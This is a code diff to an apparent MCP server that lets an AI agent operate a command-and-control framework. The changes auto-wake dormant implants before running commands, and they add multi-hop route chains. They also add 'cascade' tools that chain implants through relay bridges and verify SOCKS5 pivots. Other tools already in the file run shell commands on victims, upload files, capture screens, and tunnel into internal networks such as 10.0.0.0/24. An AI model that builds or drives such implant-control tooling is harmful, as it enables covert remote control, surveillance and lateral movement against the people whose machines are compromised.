@@ -73,7 +73,8 @@ def _err(resp: dict) -> str:
 
 
 def _online_flag(val: str) -> bool:
-    return str(val).strip() == "1"
+    """在线判定：1=在线，3=轮巡休眠中（长连接断但可唤醒，仍算主机在手）。"""
+    return str(val).strip() in ("1", "3")
 
 
 async def _fetch_clients(api: EasyShellAPI) -> list[dict]:
@@ -99,6 +100,41 @@ async def _resolve_uid(api: EasyShellAPI, uid: str) -> str:
         raise ValueError(f"UID 前缀 {uid!r} 匹配多个客户端: {', '.join(matches)}")
     return uid
 
+
+
+async def _op_uid(api: EasyShellAPI, uid: str, wait: float = 40.0) -> str:
+    """操作类工具的统一入口：解析 UID，若主机在轮巡休眠则先唤醒并等回连。
+
+    与控制台语义一致：点命令/文件/上传下载不是「排队等下一次轮巡」，而是先把长连接叫回来。
+    服务端侧已有 8 秒同步唤醒；这里再等一个轮巡周期，覆盖退避较长或刚休眠的情形。
+    """
+    resolved = await _resolve_uid(api, (uid or "").strip())
+    if not resolved:
+        return resolved
+    try:
+        items = await _fetch_clients(api)
+    except Exception:
+        return resolved
+    row = next((c for c in items if str(c.get("Uid", "")) == resolved), None)
+    if row is None:
+        return resolved
+    if not row.get("Dormant") and _online_flag(row.get("Online", "")):
+        return resolved
+    try:
+        await api.post("client/dormant", json_body={"uid": resolved, "action": "wake"})
+    except Exception:
+        return resolved
+    deadline = time.time() + max(1.0, wait)
+    while time.time() < deadline:
+        try:
+            items = await _fetch_clients(api)
+        except Exception:
+            items = []
+        row = next((c for c in items if str(c.get("Uid", "")) == resolved), None)
+        if row is not None and not row.get("Dormant") and _online_flag(row.get("Online", "")):
+            return resolved
+        await asyncio.sleep(0.5)
+    return resolved
 
 async def _fetch_tunnel_route(api: EasyShellAPI, uid: str) -> dict:
     """查询出口 UID 的多级 HOP 路由链（ParentUid 或显式 RouteChain）。"""
@@ -415,7 +451,9 @@ async def easyshell_list_clients(online_only: bool = True) -> str:
     lines = ["UID | 主机 | 内网IP | 外网IP | 用户 | 协议 | 在线"]
     lines.append("-" * 110)
     for c in items:
-        flag = "+" if _online_flag(c.get("Online", "")) else "-"
+        online = _online_flag(c.get("Online", ""))
+        # ~：轮巡休眠中（长连接断但可唤醒，仍是「主机在手」）
+        flag = "~" if (online and c.get("Dormant")) else ("+" if online else "-")
         lines.append(
             "  %s %-32s | %-12s | %-15s | %-15s | %-10s | %-8s"
             % (
@@ -429,6 +467,7 @@ async def easyshell_list_clients(online_only: bool = True) -> str:
             )
         )
     lines.append(f"共 {len(items)} 条")
+    lines.append("图例: + 在线  ~ 轮巡休眠中（可直接下发命令，会自动唤醒并恢复长连接）  - 离线")
     lines.append("提示: 下发命令/上传文件时请使用完整 UID（32 位）；仅前缀时也支持自动解析。")
     return "\n".join(lines)
 
@@ -455,7 +494,7 @@ async def easyshell_exec_cmd(uid: str, command: str, timeout: int = 30) -> str:
     """
     api = _get_api()
     try:
-        uid = await _resolve_uid(api, uid.strip())
+        uid = await _op_uid(api, uid.strip())
     except ValueError as e:
         return str(e)
 
@@ -531,7 +570,7 @@ async def easyshell_list_dir(uid: str, path: str) -> str:
     """
     api = _get_api()
     try:
-        uid = await _resolve_uid(api, uid.strip())
+        uid = await _op_uid(api, uid.strip())
     except ValueError as e:
         return str(e)
     try:
@@ -671,6 +710,7 @@ async def easyshell_start_socks5(
     force: bool = True,
     group_key: str = "",
     purpose: str = "",
+    route_chain: str = "",
 ) -> str:
     """为植入体创建 SOCKS5 隧道（端口开在 TeamServer 上，流量从植入体出口）。
 
@@ -683,9 +723,11 @@ async def easyshell_start_socks5(
         group_key: 负载组键；同端口多 implant 填相同值可轮询分担（参考 frp group）
         purpose: 这条隧道的用途，会显示在控制台隧道表里（如「打 10.0.0.0/24 内网」）；
             不填会由服务端补默认说明
+        route_chain: 多跳路由链（uid@ip:uid@ip），空=按 ParentUid 自动推断；
+            级联/多级级联需要指定非默认出口时才填
     """
     api = _get_api()
-    uid = await _resolve_uid(api, uid.strip())
+    uid = await _op_uid(api, uid.strip())
 
     if force:
         lst = await api.get("socks5/list", params={"uid": uid, "page": 1, "page_size": 50})
@@ -714,6 +756,7 @@ async def easyshell_start_socks5(
         "Password": password,
         "Type": "socks5",
         "GroupKey": group_key.strip(),
+        **({"RouteChain": route_chain.strip()} if route_chain.strip() else {}),
         **_tunnel_remark(purpose),
     })
     if not _ok(resp):
@@ -1057,7 +1100,7 @@ async def easyshell_upload_file(uid: str, local_path: str, remote_path: str) -> 
     """
     api = _get_api()
     try:
-        uid = await _resolve_uid(api, uid.strip())
+        uid = await _op_uid(api, uid.strip())
     except ValueError as e:
         return str(e)
     p = Path(local_path)
@@ -1158,7 +1201,7 @@ async def easyshell_screen_capture(
     """
     api = _get_api()
     try:
-        uid = await _resolve_uid(api, uid.strip())
+        uid = await _op_uid(api, uid.strip())
     except ValueError as e:
         return str(e)
     params = {"uid": uid}
@@ -1238,7 +1281,7 @@ async def easyshell_screen_history(uid: str, page_size: int = 20) -> str:
     """
     api = _get_api()
     try:
-        uid = await _resolve_uid(api, uid.strip())
+        uid = await _op_uid(api, uid.strip())
     except ValueError as e:
         return str(e)
     try:
@@ -1755,7 +1798,7 @@ async def easyshell_get_client(uid: str) -> str:
         return "查询失败或无客户端"
     uid_in = uid.strip()
     try:
-        uid_resolved = await _resolve_uid(api, uid_in)
+        uid_resolved = await _op_uid(api, uid_in)
     except ValueError as e:
         return str(e)
     for c in items:
@@ -1952,7 +1995,7 @@ async def easyshell_upload_status(uid: str) -> str:
     """
     api = _get_api()
     try:
-        uid = await _resolve_uid(api, uid.strip())
+        uid = await _op_uid(api, uid.strip())
     except ValueError as e:
         return str(e)
     resp = await api.get("client/uploads/info", params={"uid": uid})
@@ -2921,7 +2964,7 @@ async def easyshell_start_tcp_tunnel(
         purpose: 这条隧道的用途，会显示在控制台隧道表里；不填会由服务端补默认说明
     """
     api = _get_api()
-    uid = await _resolve_uid(api, uid.strip())
+    uid = await _op_uid(api, uid.strip())
     if local_port <= 0:
         s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         s.bind(("127.0.0.1", 0))
@@ -2959,7 +3002,7 @@ async def easyshell_get_tunnel_route(uid: str) -> str:
         uid: 出口植入体 UID（可传前缀，自动解析）
     """
     api = _get_api()
-    uid = await _resolve_uid(api, uid.strip())
+    uid = await _op_uid(api, uid.strip())
     data = await _fetch_tunnel_route(api, uid)
     if not data:
         return f"查询失败或 UID 无效: {uid}"
@@ -2985,10 +3028,10 @@ async def easyshell_set_topology_parent(uid: str, parent_uid: str = "") -> str:
         parent_uid: 上级植入体 UID；留空清除上级，改回自动推断
     """
     api = _get_api()
-    uid = await _resolve_uid(api, uid.strip())
+    uid = await _op_uid(api, uid.strip())
     parent = parent_uid.strip()
     if parent:
-        parent = await _resolve_uid(api, parent)
+        parent = await _op_uid(api, parent)
     if parent == uid:
         return "不能将自身设为上级"
     resp = await api.post("client/topology/parent", json_body={"uid": uid, "ParentUid": parent})
@@ -3025,7 +3068,7 @@ async def easyshell_start_backward_tunnel(
         purpose: 这条隧道的用途，会显示在控制台隧道表里；不填会由服务端补默认说明
     """
     api = _get_api()
-    uid = await _resolve_uid(api, uid.strip())
+    uid = await _op_uid(api, uid.strip())
     if force:
         lst = await api.get("socks5/list", params={"uid": uid, "page": 1, "page_size": 50})
         if _ok(lst):
@@ -3216,6 +3259,119 @@ async def site_tunnel_stop(tunnel_id: str) -> str:
 #   webshell_* 精选工具 + webshell_rpc 逃生口；
 #   注册在 easyshell_* 之后，命名不与既有工具冲突（skill 文档引用的 easyshell_* 不变）。
 # ============================================================
+# ============================================================
+# 级联（cascade）专项工具：多级级联建桥 + 端到端自检
+#
+#   easyshell_cascade_bridge  —— 在父机上创建/复用「级联上线桥」（relay-address）
+#   easyshell_cascade_verify  —— 建隧道→探测→清理，一条命令验收级联链路
+#
+# 多级级联做法（每级走同一段逻辑）：
+#   第1级: cascade_bridge(uid=父机) → 得到 tcp://IP:10800
+#   第2级: 用上面的 address 作为 outboundProxy 生成子机；上线后 cascade_bridge(uid=第2级)
+#   第3级: 用第2级返回的 address 生成第3级子机 …… 逐级重复，N 级同理。
+# ============================================================
+
+
+@mcp.tool()
+async def easyshell_cascade_bridge(
+    uid: str,
+    port: int = 10800,
+    listener: str = "tcp",
+    ip: str = "",
+    force_new: bool = False,
+) -> str:
+    """在指定主机上创建/复用「级联上线桥」，返回子机应使用的出口地址。
+
+    多级级联：对第 1 级建桥 → 用返回的 address 作为第 2 级子机的 outboundProxy
+    → 第 2 级上线后再对它建桥 → 第 3 级子机用第 2 级返回的 address，逐级重复。
+
+    Args:
+        uid: 作为「父机」的主机 UID（级联链上一跳）
+        port: 桥上监听端口（默认 10800）
+        listener: 子机将使用的协议/监听地址（默认 tcp；也可传 tcp://1.2.3.4:8080 指定地址）
+        ip: 多网卡时手动指定中继网段 IP（空=自动：手动级联IP>内网IP>外网IP）
+        force_new: True 强制新建桥（不复用已有桥）
+    """
+    api = _get_api()
+    uid = await _op_uid(api, uid.strip())
+    body = {
+        "uid": uid,
+        "listener": (listener or "tcp").strip(),
+        "port": str(port or 10800),
+        "preview": False,
+        "forceNew": bool(force_new),
+    }
+    if ip.strip():
+        body["ip"] = ip.strip()
+    resp = await api.post("client/relay-address", json_body=body)
+    if not _ok(resp):
+        return f"级联桥创建失败: {_err(resp)}"
+    data = resp.get("data") or {}
+    address = str(data.get("address") or "")
+    if not address:
+        return f"级联桥创建失败（无地址返回）: {str(data)[:200]}"
+    lines = [
+        f"级联桥{'复用' if data.get('reuse') else '新建'}: {address}",
+        f"父机 uid: {uid[:12]}",
+        f"桥监听: {data.get('listenerType')}://{data.get('ip')}:{data.get('listenerPort')}",
+    ]
+    segs = data.get("segments") or []
+    if isinstance(segs, list) and segs:
+        lines.append("可选出口段: " + ", ".join(
+            f"{s.get('ip')}({s.get('source')})" for s in segs if isinstance(s, dict)))
+    lines.append(
+        "下一步：生成子机时 listener 填 TeamServer 的 C2 地址、outboundProxy 填上面的 address；"
+        "子机上线后若要再接一级，对它再调本工具。")
+    return "\n".join(lines)
+
+
+@mcp.tool()
+async def easyshell_cascade_verify(
+    uid: str,
+    target: str = "127.0.0.1:80",
+    port: int = 0,
+    keep: bool = False,
+) -> str:
+    """级联链路端到端自检：建 SOCKS5 隧道 → 经隧道探测目标 → 默认自动清理。
+
+    Args:
+        uid: 待验证的出口主机 UID（级联场景填子机 UID）
+        target: 探测目标 host:port（默认 127.0.0.1:80）
+        port: 隧道端口，0=自动选空闲端口
+        keep: True 保留隧道（便于随后手工 curl / 挂代理池）
+    """
+    api = _get_api()
+    uid = await _op_uid(api, uid.strip())
+    if port <= 0:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.bind(("127.0.0.1", 0))
+        port = s.getsockname()[1]
+        s.close()
+    resp = await api.post("socks5/start", json_body={
+        "uid": uid, "Socks5port": str(port), "Type": "socks5",
+        **_tunnel_remark("cascade-verify"),
+    })
+    if not _ok(resp):
+        return f"建隧道失败: {_err(resp)}"
+
+    route_hint = _format_route_hint(await _fetch_tunnel_route(api, uid))
+    probe = await easyshell_tunnel_probe(uid=uid, port=port, target=target)
+    passed = ("不通" not in probe) and ("失败" not in probe)
+
+    if not keep:
+        await api.post("socks5/close", json_body={"uid": uid, "Socks5port": str(port)})
+        await api.post("socks5/delete", json_body={"uid": uid, "Socks5port": str(port)})
+
+    tail = ("（隧道已清理）" if not keep
+            else f"（隧道保留: curl --socks5 127.0.0.1:{port} http://{target}）")
+    return "\n".join([
+        f"级联链路验证: {'通过' if passed else '失败'}  出口={uid[:12]}  目标={target}",
+        probe.strip(),
+        route_hint,
+        tail,
+    ])
+
+
 register_webshell_tools(mcp, api_factory=_get_ws_api)
 
 
